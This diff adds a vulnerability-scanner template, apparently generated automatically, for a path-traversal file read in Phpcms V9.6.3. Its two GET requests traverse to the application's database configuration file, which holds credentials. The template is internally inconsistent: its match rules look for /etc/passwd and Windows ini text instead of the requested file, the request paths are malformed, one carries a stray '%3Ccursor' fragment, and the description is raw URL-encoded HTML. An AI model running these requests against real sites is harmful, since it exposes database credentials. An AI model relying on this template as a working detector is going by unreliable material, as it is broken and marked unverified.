@@ -1,0 +1,79 @@
+Id:
+VulnIde: 'vuln-Tss-3355'
+Name: 'Phpcms V9.6.3 文件包含漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/m=search&a=public_get_suggest_keyword&q=../../phpsso_server/caches/configs/database.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/m=search&a=public_get_suggest_keyword&q=../../phpsso_server/caches/configs/database.php%3Ccursor'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Phpcms V9.6.3 文件包含漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="65280c2bf7c46c97829329beb3dca314" id="nSL3I"%3E一、漏洞简介%3C/h2%3E%3Ch2 data-lake-id="14f27b7415aee5a6425d7d81af7d527c" id="wH9pM"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="65a60101a12e5a47d2c5cd5ba37961b5"%3EPhpcms V9.6.3%3C/p%3E%3Ch2 data-lake-id="96aee396d3659377668a16806b0612b2" id="7fcdY"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="c3204706b642b7f3fecfe492544425a6"%3E%3Ccode%3E%3Ca href="http://www.0-sec.org/m=search&a=public_get_suggest_keyword&q=../../phpsso_server/caches/configs/database.php" target="_blank"%3Ehttp://www.0-sec.org/m=search&a=public_get_suggest_keyword&q=../../phpsso_server/caches/configs/database.php%3Ccursor /%3E%3C/a%3E%3C/code%3E%3C/p%3E
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-561）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=100561
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Phpcms V9.6.3 文件包含漏洞
+    Description: |
+      【语料描述】Phpcms V9.6.3 文件包含漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="65280c2bf7c46c97829329beb3dca314" id="nSL3I"%3E一、漏洞简介%3C/h2%3E%3Ch2 data-lake-id="14f27b7415aee5a6425d7d81af7d527c" id="wH9pM"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="65a60101a12e5a47d2c5cd5ba37961b5"%3EPhpcms V9.6.3%3C/p%3E%3Ch2 data-lake-id="96aee396d3659377668a16806b0612b2" id="7fcdY"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="c3204706b642b7f3fecfe492544425a6"%3E%3Ccode%3E%3Ca href="http://www.0-sec.org/m=search&a=public_get_suggest_keyword&q=../../phpsso_server/caches/configs/database.php" target="_blank"%3Ehttp://www.0-sec.org/m=search&a=public_get_suggest_keyword&q=../../phpsso_server/caches/configs/database.php%3Ccursor /%3E%3C/a%3E%3C/code%3E%3C/p%3E
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-561）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-561)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-561). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
